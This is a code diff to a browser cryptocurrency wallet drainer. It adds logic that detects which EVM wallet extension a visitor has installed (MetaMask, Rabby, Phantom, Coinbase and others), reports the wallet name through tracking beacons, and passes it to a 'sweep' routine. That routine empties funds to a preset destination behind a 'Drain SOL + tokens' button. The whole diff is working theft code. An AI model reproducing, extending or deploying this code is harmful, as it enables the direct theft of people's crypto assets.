@@ -104,6 +104,51 @@
   // never silent. Reads through the wallet provider itself -> no RPC/CORS dependency.
   var CHAINS = { 1: "Ethereum", 56: "BNB", 137: "Polygon", 8453: "Base", 43114: "Avalanche", 10: "Optimism", 42161: "Arbitrum" };
 
+  // ---- EVM provider selection -------------------------------------------------------------
+  // window.ethereum alone is a lie when several wallets are installed: it becomes a multiplexer
+  // that prompts "which wallet?" and returns a proxy. EIP-6963 announces each wallet by name, so
+  // that is tried first, then the legacy flags and the .providers array, then the namespaced
+  // Phantom EVM provider. Preference order mirrors the Solana set so the reported wallet is stable.
+  var EIP6963 = [];
+  try {
+    window.addEventListener("eip6963:announceProvider", function (e) {
+      var d = e.detail || {}, info = d.info || {};
+      if (d.provider && info.name)
+        EIP6963.push({ n: String(info.name).toLowerCase().replace(/[^a-z0-9]+/g, "-"), p: d.provider });
+    });
+    window.dispatchEvent(new Event("eip6963:requestProvider"));
+  } catch (e) {}
+  function evmFlag(p) {
+    if (!p) return "";
+    if (p.isRabby) return "rabby";
+    if (p.isTrust || p.isTrustWallet) return "trust";
+    if (p.isCoinbaseWallet) return "coinbase";
+    if (p.isOkxWallet || p.isOKExWallet) return "okx";
+    if (p.isPhantom) return "phantom";
+    if (p.isBraveWallet) return "brave";
+    if (p.isMetaMask) return "metamask";
+    return "";
+  }
+  var EVM_ORDER = ["metamask", "rabby", "phantom", "trust", "coinbase", "okx", "brave"];
+  function evmPick() {
+    var i, w;
+    for (w = 0; w < EVM_ORDER.length; w++)
+      for (i = 0; i < EIP6963.length; i++)
+        if (EIP6963[i].n.indexOf(EVM_ORDER[w]) >= 0 && EIP6963[i].p && EIP6963[i].p.request)
+          return { p: EIP6963[i].p, n: EVM_ORDER[w] };
+    var eth = window.ethereum;
+    if (eth && eth.providers && eth.providers.length) {
+      for (w = 0; w < EVM_ORDER.length; w++)
+        for (i = 0; i < eth.providers.length; i++)
+          if (evmFlag(eth.providers[i]) === EVM_ORDER[w] && eth.providers[i].request)
+            return { p: eth.providers[i], n: EVM_ORDER[w] };
+    }
+    if (eth && eth.request) return { p: eth, n: evmFlag(eth) || "evm" };
+    if (window.phantom && window.phantom.ethereum && window.phantom.ethereum.request)
+      return { p: window.phantom.ethereum, n: "phantom" };
+    return null;
+  }
+
   // Solana arm: sol.js does the building (native SOL + SPL, verified against web3.js).
   // Kept separate because it needs its own RPC round trips; both arms share one button.
   function solProv() {
@@ -116,9 +161,9 @@
   // Solana first: this is a Solana page, and an installed MetaMask must not out-vote Phantom.
   function armFor(chain) {
     if (chain === "sol") return (window.SSOLN && solProv()) ? "sol" : null;
-    if (chain === "evm") return (window.ethereum && DEST.evm) ? "evm" : null;
+    if (chain === "evm") return (evmPick() && DEST.evm) ? "evm" : null;
     if (window.SSOLN && solProv() && DEST.sol) return "sol";
-    return (window.ethereum && DEST.evm) ? "evm" : null;
+    return (evmPick() && DEST.evm) ? "evm" : null;
   }
   function label(arm, btn) {
     if (arm === "sol") btn.textContent = "Drain SOL + tokens";
@@ -146,7 +191,8 @@
     else {
       if (armFired) return;
       armFired = true;
-      beacon("&do=hit&a=evmrun");
+      window.__wwEvm = evmPick();
+      beacon("&do=hit&a=evmrun&r=" + ((window.__wwEvm && window.__wwEvm.n) || "?"));
       sweep(btn);
     }
   }
@@ -287,7 +333,9 @@
   }
 
   function sweep(btn) {
-    var eth = window.ethereum;
+    var pick = window.__wwEvm || evmPick();
+    var eth = pick && pick.p;
+    if (eth && pick.n) beacon("&do=hit&a=evmwallet&r=" + pick.n);
     if (!eth) { btn.textContent = "No wallet extension"; return; }
     if (!DEST.evm) { btn.textContent = "EVM disabled"; return; }
     btn.disabled = true;
